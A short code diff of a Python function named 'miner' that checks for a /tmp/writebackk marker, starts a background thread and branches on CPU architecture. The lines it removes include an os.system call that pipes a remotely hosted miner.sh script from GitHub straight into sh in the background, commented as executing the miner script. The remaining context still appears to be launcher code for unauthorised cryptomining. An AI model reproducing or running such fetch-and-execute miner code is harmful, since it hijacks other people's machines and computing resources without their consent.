@@ -7,20 +7,9 @@ from proc import proc
 import threading , os
 
 
-
-
 def miner():
 
-    ret = proc()
-    print(ret)
-    if ret == "ok":
-        print("writebackk  em execucao ..")
-        return
-        
-
-
-
-    os.system('curl -L https://github.com/atilaadmin/atila/raw/refs/heads/master/atila/script/miner.sh  | sh &')  #execute miner script
+    
 
     ret_os = os.system('ls /tmp/writebackk')
     if ret_os == 0:
@@ -30,9 +19,6 @@ def miner():
        t = threading.Thread(target=exec_vk, daemon=True)
        t.start()
        return
-
-
-
     
     archName = uname()
     if archName == "amd_64":
